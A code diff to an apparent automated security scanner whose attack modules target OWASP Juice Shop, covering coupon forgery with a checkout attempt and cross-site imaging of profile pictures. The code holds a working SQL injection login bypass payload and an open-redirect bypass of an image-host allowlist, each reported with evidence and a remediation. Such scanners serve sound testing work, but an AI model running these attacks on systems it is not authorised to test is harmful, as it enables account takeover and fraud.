@@ -78,6 +78,8 @@ class CouponMinting(AttackModule):
         if r2 is not None and 200 <= r2.status_code < 300:
             body = r2.text or ""
             if "80" in body or "discount" in body.lower():
+                from .logic import try_checkout
+                note = try_checkout(ctx, base, headers, bid)
                 return [Finding(
                     title="Self-minted coupon accepted (Z85 'MMMYY-DD' forgery)",
                     severity="high",
@@ -89,6 +91,7 @@ class CouponMinting(AttackModule):
                         "coupon dated right now and the basket accepted it. "
                         "No signing, no server-side coupon registry — the "
                         "client's claim is the truth."
+                        + ((" " + note) if note else "")
                     ),
                     remediation="Sign coupons (HMAC) or keep a server-side "
                                 "coupon registry.",
@@ -209,6 +212,21 @@ class YamlBomb(AttackModule):
         return []
 
 
+def _post_field(ctx, url, field, value, headers):
+    """POST one field trying the transports profile endpoints use:
+    form-encoded, JSON, then multipart (multer-style upload middleware
+    ignores the first two). Returns the first 2xx response, else the last."""
+    last = None
+    for kw in ({"data": {field: value}},
+               {"json": {field: value}},
+               {"files": {field: (None, value)}}):
+        r = ctx.client.post(url, headers=headers, **kw)
+        last = r
+        if r is not None and 200 <= r.status_code < 300:
+            return r
+    return last
+
+
 @register
 class CrossSiteImaging(AttackModule):
     name = "cross_site_imaging"
@@ -222,41 +240,71 @@ class CrossSiteImaging(AttackModule):
 
     def run(self, ctx: AttackContext) -> list[Finding]:
         base = _base(ctx.client)
-        r = ctx.client.post(base + "/rest/user/login",
-                            json={"email": "admin@juice-sh.op'--", "password": "x"})
-        authn = _json(r) if r is not None else None
-        token = (((authn or {}).get("authentication") or {}).get("token"))
-        if not token:
-            return []
-        headers = {"Authorization": f"Bearer {token}"}
+        sess = getattr(ctx, "session", None)
+        headers = dict(sess.auth_headers) if sess and sess.authenticated else {}
+        if not headers:
+            r = ctx.client.post(base + "/rest/user/login",
+                                json={"email": "admin@juice-sh.op'--",
+                                      "password": "x"})
+            authn = _json(r) if r is not None else None
+            token = ((authn or {}).get("authentication") or {}).get("token") \
+                if isinstance(authn, dict) else None
+            if not token:
+                return []
+            headers = {"Authorization": f"Bearer {token}"}
+        # Redirect-wrapped first: bypassing the image-host allowlist via the
+        # app's own redirect is the vulnerability; a direct external URL the
+        # allowlist happens to permit proves less.
         candidates = [
-            "https://cataas.com/cat",
             "/redirect?to=https://cataas.com/cat",
             "//cataas.com/cat",
+            "https://cataas.com/cat",
         ]
+        accepted = None
         for url in candidates:
-            r = ctx.client.post(base + "/profile/image/url",
-                                json={"imageUrl": url}, headers=headers)
-            if r is not None and 200 <= r.status_code < 300:
-                return [Finding(
-                    title=f"Cross-site imaging: external image hotlinked into profile ({url[:40]})",
-                    severity="low",
-                    category="security-misconfiguration",
-                    endpoint=base + "/profile/image/url",
-                    description=(
-                        f"The profile image accepted an external URL "
-                        f"({url[:60]}). The application now serves third-party "
-                        "content as its own — tracking pixels, content "
-                        "spoofing, and image-based attacks follow."
-                    ),
-                    remediation="Allowlist image hosts or proxy-and-cache "
-                                "external images.",
-                    evidence=Evidence(method="POST", url=base + "/profile/image/url",
-                                      status=r.status_code,
-                                      request_body=json.dumps({"imageUrl": url}),
-                                      response_headers=dict(r.headers),
-                                      response_body=(r.text or "")[:300]),
-                    confidence="confirmed",
-                    tags=["cross-site-imaging", "hotlink", "a05"],
-                )]
+            r = _post_field(ctx, base + "/profile/image/url",
+                            "imageUrl", url, headers)
+            if r is None or not (200 <= r.status_code < 300):
+                continue
+            accepted = (url, r)
+            # Verify storage: the profile must now serve this image URL.
+            for read in ("/profile", "/rest/user/whoami"):
+                got = ctx.client.get(base + read, headers=headers)
+                if got is not None and ("cataas.com" in (got.text or "")
+                                        or url in (got.text or "")):
+                    return [Finding(
+                        title=f"Cross-site imaging: external image hotlinked into profile ({url[:40]})",
+                        severity="low", category="security-misconfiguration",
+                        endpoint=base + "/profile/image/url",
+                        description=(
+                            f"The profile image accepted {url[:60]} and "
+                            f"`{read}` now serves the third-party image as "
+                            "the application's own content — tracking "
+                            "pixels, content spoofing, and image-based "
+                            "attacks follow."),
+                        remediation="Allowlist image hosts or proxy-and-cache external images.",
+                        evidence=Evidence(method="POST",
+                                          url=base + "/profile/image/url",
+                                          status=r.status_code,
+                                          request_body=json.dumps({"imageUrl": url}),
+                                          response_headers=dict(r.headers),
+                                          response_body=(got.text or "")[:300]),
+                        confidence="confirmed",
+                        tags=["cross-site-imaging", "hotlink", "a05"])]
+        if accepted is not None:
+            url, r = accepted
+            return [Finding(
+                title="Cross-site imaging: external image URL accepted (storage unverified)",
+                severity="low", category="security-misconfiguration",
+                endpoint=base + "/profile/image/url",
+                description=(f"The profile image endpoint accepted {url[:60]} "
+                             "but the stored value could not be read back."),
+                remediation="Allowlist image hosts or proxy-and-cache external images.",
+                evidence=Evidence(method="POST", url=base + "/profile/image/url",
+                                  status=r.status_code,
+                                  request_body=json.dumps({"imageUrl": url}),
+                                  response_headers=dict(r.headers),
+                                  response_body=(r.text or "")[:300]),
+                confidence="suspected",
+                tags=["cross-site-imaging", "hotlink", "a05"])]
         return []
